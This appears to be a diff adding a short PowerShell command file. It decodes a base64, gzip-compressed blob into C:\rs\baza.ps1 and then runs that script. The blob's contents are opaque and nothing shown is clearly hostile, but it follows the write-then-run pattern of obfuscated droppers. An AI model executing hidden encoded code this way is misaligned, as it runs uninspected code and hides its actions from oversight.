@@ -1,0 +1,9 @@
+bez-zrzutu
+limit 1700
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\baza.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICDR3N2sCA2JhemEucHMxAH2PMU/DMBCF9/yKU4Xo5ARadWilIqGoYkEKokgsXZzzJXFxbGOfKwZ+PCYBiYnpnk733vfu6hCCC/fI2tmnQB0Fskj7Ze0sa5toWfSaAY2zBOIdhFDkeYDNTZbWiahtb0i0QVocYGD2cVdV2TKktkQ3VrWRrEP1TH3KitTRS6TyO7PenUI8tTISrO6ubwtUf1YzdSB8c4l/wSwzY7tF2nSr9WyyTuVe4kIh5gcK60dAPVeTSeWMSXbJqukePuFIhpBF057zAPEoI8NmzokYtOdYtUkbJQYynkI5nuMPyn/A5A3Oiotmgunuv9x1sXhoXprXw6L4At7WZkpoAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\baza.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\baza.ps1').Length
+XX
+ps <<XX
+C:\rs\baza.ps1 2>&1 | Select-Object -Last 12
+XX
